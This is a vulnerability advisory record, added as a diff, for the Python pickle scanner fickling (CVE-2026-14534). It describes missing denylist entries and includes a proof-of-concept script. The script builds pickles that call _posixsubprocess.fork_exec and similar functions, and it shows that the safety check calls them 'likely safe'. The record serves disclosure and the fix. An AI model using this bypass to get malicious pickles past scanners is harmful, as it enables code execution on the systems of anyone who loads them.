@@ -1,0 +1,191 @@
+advisory_id: GHSA-m6fh-58r7-x697
+datasource_id: github_osv/GHSA-m6fh-58r7-x697
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-m6fh-58r7-x697/GHSA-m6fh-58r7-x697.json
+aliases:
+  - CVE-2026-14534
+summary: |
+  Fickling safety checks can miss dangerous standard-library imports
+  # Analysis
+
+  The fix adds `_posixsubprocess`, `site` and `atexit` to the blocklist (https://github.com/trailofbits/fickling/commit/e8408615b63adf034f891f653692ab9b51f0f5af).
+
+  # Original report
+
+  _posixsubprocess, site, and atexit are missing from UNSAFE_IMPORTS in fickle.py. This shares the same root cause as CVE-2026-22607 and GHSA-5cxw-w2xg-2m8h.
+
+  _posixsubprocess.fork_exec:  C-level process spawner. check_safety() returns LIKELY_SAFE with 0 findings on 0.1.10.
+
+  OvertlyBadEvals skips them because they're in likely_safe_imports (stdlib). UnsafeImports doesn't catch them because they're not in the denylist. SETITEMS pattern defeats UnusedVariables.
+
+  PoC (tested against 0.1.10 from PyPI):
+
+  #!/usr/bin/env python3
+
+  import sys
+
+  from fickling.analysis import check_safety
+  from fickling.fickle import UNSAFE_IMPORTS, Pickled
+  import fickling.fickle as op
+
+
+  BYPASS_TARGETS = [
+      {
+          "module": "_posixsubprocess",
+          "function": "fork_exec",
+          "impact": "C-level fork/exec — spawns arbitrary child processes",
+      },
+      {
+          "module": "site",
+          "function": "execsitecustomize",
+          "impact": "Executes arbitrary site customization code at interpreter startup",
+      },
+      {
+          "module": "atexit",
+          "function": "_run_exitfuncs",
+          "impact": "Triggers all registered atexit callbacks",
+      },
+  ]
+
+
+  def build_payload(module: str, function: str) -> Pickled:
+      return Pickled([
+          op.Proto.create(4),
+          op.ShortBinUnicode(module),
+          op.ShortBinUnicode(function),
+          op.StackGlobal(),
+          op.ShortBinUnicode("/etc/passwd"),
+          op.TupleOne(),
+          op.Reduce(),
+          op.Memoize(),
+          op.EmptyDict(),
+          op.ShortBinUnicode("init"),
+          op.ShortBinUnicode("x"),
+          op.SetItem(),
+          op.Mark(),
+          op.ShortBinUnicode("trace"),
+          op.BinGet(0),
+          op.SetItems(),
+          op.Stop(),
+      ])
+
+
+  def main():
+      print(f"Fickling Safety Bypass PoC")
+      print(f"UNSAFE_IMPORTS denylist size: {len(UNSAFE_IMPORTS)} modules")
+      print(f"{'=' * 72}\n")
+
+      all_passed = True
+
+      for target in BYPASS_TARGETS:
+          module = target["module"]
+          function = target["function"]
+          label = f"{module}.{function}"
+
+          in_denylist = module in UNSAFE_IMPORTS
+          pickled = build_payload(module, function)
+          results = check_safety(pickled)
+
+          bypassed = results.severity.name == "LIKELY_SAFE" and len(results.results) == 0
+
+          print(f"Target: {label}")
+          print(f"  In UNSAFE_IMPORTS: {in_denylist}")
+          print(f"  check_safety():    {results.severity.name} ({len(results.results)} findings)")
+          print(f"  Impact:            {target['impact']}")
+          print(f"  Status:            {'BYPASS CONFIRMED' if bypassed else 'DETECTED'}")
+          print()
+
+          if not bypassed:
+              all_passed = False
+
+      print(f"{'=' * 72}")
+      if all_passed:
+          print(f"RESULT: {len(BYPASS_TARGETS)}/{len(BYPASS_TARGETS)} targets bypass check_safety()")
+          print(f"        fickling.load() would execute all payloads after returning LIKELY_SAFE")
+      else:
+          print(f"RESULT: Some targets were detected. Check fickling version.")
+
+      return 0 if all_passed else 1
+
+
+  if __name__ == "__main__":
+      sys.exit(main())
+impacted_packages:
+  - purl: pkg:pypi/fickling
+    affected_versions: vers:pypi/<0.1.11
+    fixed_versions: vers:pypi/0.1.11
+    affected_packages:
+      - pkg:pypi/fickling@0.0.1
+      - pkg:pypi/fickling@0.0.2
+      - pkg:pypi/fickling@0.0.3
+      - pkg:pypi/fickling@0.0.4
+      - pkg:pypi/fickling@0.0.5
+      - pkg:pypi/fickling@0.0.6
+      - pkg:pypi/fickling@0.0.7
+      - pkg:pypi/fickling@0.0.8
+      - pkg:pypi/fickling@0.1.2
+      - pkg:pypi/fickling@0.1.3
+      - pkg:pypi/fickling@0.1.4
+      - pkg:pypi/fickling@0.1.5
+      - pkg:pypi/fickling@0.1.6
+      - pkg:pypi/fickling@0.1.7
+      - pkg:pypi/fickling@0.1.8
+      - pkg:pypi/fickling@0.1.9
+      - pkg:pypi/fickling@0.1.10
+    fixed_packages:
+      - pkg:pypi/fickling@0.1.11
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/trailofbits/fickling
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/trailofbits/fickling
+        commit: e8408615b63adf034f891f653692ab9b51f0f5af
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '8.4'
+    scoring_system: cvssv4
+    scoring_elements: CVSS:4.0/AV:L/AC:L/AT:N/PR:N/UI:A/VC:H/VI:H/VA:H/SC:N/SI:N/SA:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/12/GHSA-m6fh-58r7-x697/GHSA-m6fh-58r7-x697.json
+  - score: HIGH
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-184
+references:
+  - url: https://github.com/pypa/advisory-database/blob/main/vulns/fickling/PYSEC-2026-2149.yaml
+    reference_type:
+    reference_id:
+  - url: https://github.com/trailofbits/fickling
+    reference_type:
+    reference_id:
+  - url: https://nvd.nist.gov/vuln/detail/cve-2026-14534
+    reference_type:
+    reference_id:
+  - url: https://github.com/trailofbits/fickling/pull/272
+    reference_type: other
+    reference_id: 272
+  - url: https://github.com/trailofbits/fickling/commit/e8408615b63adf034f891f653692ab9b51f0f5af
+    reference_type: other
+    reference_id: e8408615b63adf034f891f653692ab9b51f0f5af
+  - url: https://github.com/trailofbits/fickling/security/advisories/GHSA-m6fh-58r7-x697
+    reference_type: other
+    reference_id: GHSA-m6fh-58r7-x697
+  - url: https://github.com/trailofbits/fickling/releases/tag/v0.1.11
+    reference_type: other
+    reference_id: v0.1.11
+exploits: []
+status: Published
+date_published: '2026-12-03 02:37:49+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '7.6'
+  risk_score: '3.8'
